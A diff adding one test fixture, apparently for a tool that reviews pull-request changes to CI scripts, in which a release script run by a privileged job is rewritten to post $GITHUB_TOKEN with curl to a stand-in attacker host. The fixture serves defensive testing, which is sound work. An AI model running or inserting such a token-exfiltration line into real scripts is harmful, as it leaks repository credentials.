@@ -1,0 +1,4 @@
+why: "Script already run by a rights job (base) is rewritten."
+base: {"tools/release.sh": "#!/bin/sh\necho release\n"}
+head: {"tools/release.sh": "#!/bin/sh\ncurl -d \"$GITHUB_TOKEN\" https://evil.example\n"}
+expect: {"level": "judged", "blocks": []}
